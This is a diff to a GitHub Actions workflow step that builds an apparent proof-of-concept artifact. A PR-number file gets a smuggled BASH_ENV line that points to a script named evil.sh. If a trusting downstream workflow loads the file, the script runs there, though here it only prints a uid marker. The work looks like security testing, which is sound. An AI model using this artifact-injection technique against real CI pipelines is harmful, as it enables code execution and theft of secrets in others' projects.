@@ -8,12 +8,10 @@ jobs:
       - name: Prepare artifact
         run: |
           mkdir -p payload
-          printf '123
-BASH_ENV=/home/runner/work/Result/Result/evil.sh
-' > payload/pr-number.txt
-          printf '#!/bin/bash
-echo "POC-ARTIFACT-ENV-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME}" >&2
-' > payload/evil.sh
+          echo 123 > payload/pr-number.txt
+          echo 'BASH_ENV=/home/runner/work/Result/Result/evil.sh' >> payload/pr-number.txt
+          echo '#!/bin/bash' > payload/evil.sh
+          echo 'echo "POC-ARTIFACT-ENV-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME}" >&2' >> payload/evil.sh
       - name: Upload artifact
         uses: actions/upload-artifact@v4
         with:
